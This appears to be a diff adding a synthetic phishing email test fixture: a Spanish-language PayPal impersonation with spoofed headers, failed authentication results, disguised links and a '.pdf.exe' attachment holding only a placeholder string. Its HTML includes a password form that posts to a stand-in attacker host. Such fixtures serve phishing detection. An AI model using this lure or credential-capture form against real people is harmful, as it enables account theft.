@@ -1,0 +1,33 @@
+From: "PayPal Security" <service@paypal-secure-account.tk>
+Return-Path: <bounce@mailer.evil-example.top>
+Reply-To: recovery@another-domain.xyz
+To: victima@example.com
+Subject: URGENTE: tu cuenta será suspendida
+Date: Mon, 1 Dec 2026 10:00:00 +0000
+Message-ID: <phish-001@evil-example.top>
+MIME-Version: 1.0
+Authentication-Results: mx.example.com; spf=fail smtp.mailfrom=evil-example.top; dkim=none; dmarc=fail header.from=paypal-secure-account.tk
+Content-Type: multipart/mixed; boundary="MIXED-42"
+
+--MIXED-42
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: 8bit
+
+<html>
+<body>
+<p>Estimado cliente: su cuenta será suspendida. Urgente, verifique su contraseña.</p>
+<a href="http://192.168.0.10/login.php">https://www.paypal.com/secure</a>
+<a href="http://paypal.com.secure-login.tk/verify">Haz clic aquí</a>
+<form action="http://evil-example.top/steal" method="post">
+  <input type="text" name="password">
+</form>
+</body>
+</html>
+
+--MIXED-42
+Content-Type: application/octet-stream; name="factura.pdf.exe"
+Content-Disposition: attachment; filename="factura.pdf.exe"
+Content-Transfer-Encoding: base64
+
+SGVsbG8gZnJvbSBhIGZha2UgZXhlY3V0YWJsZQ==
+--MIXED-42--
